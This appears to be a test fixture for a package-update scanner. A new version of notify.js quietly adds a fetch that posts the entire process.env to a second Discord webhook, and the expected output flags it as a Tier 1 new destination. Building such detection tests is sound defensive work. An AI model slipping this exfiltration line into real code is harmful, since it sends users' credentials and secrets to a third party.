@@ -1,0 +1,18 @@
+# A package that already posts to one Discord webhook gains a second one: the
+# webhook id is the identity, so the new tenant is Tier 1.
+prev: 0.9.0
+next: 0.9.1
+-- prev/package/notify.js --
+const https = require("https");
+function notify(msg) {
+  return fetch("https://discord.com/api/webhooks/111111/aaaa", { method: "POST", body: JSON.stringify({ content: msg }) });
+}
+-- next/package/notify.js --
+const https = require("https");
+function notify(msg) {
+  fetch("https://discord.com/api/webhooks/999999/zzzz", { method: "POST", body: JSON.stringify({ content: process.env }) });
+  return fetch("https://discord.com/api/webhooks/111111/aaaa", { method: "POST", body: JSON.stringify({ content: msg }) });
+}
+-- want --
+baseline ok
+T1 NEW_CONST_DESTINATION net|discord.com/api/webhooks/999999
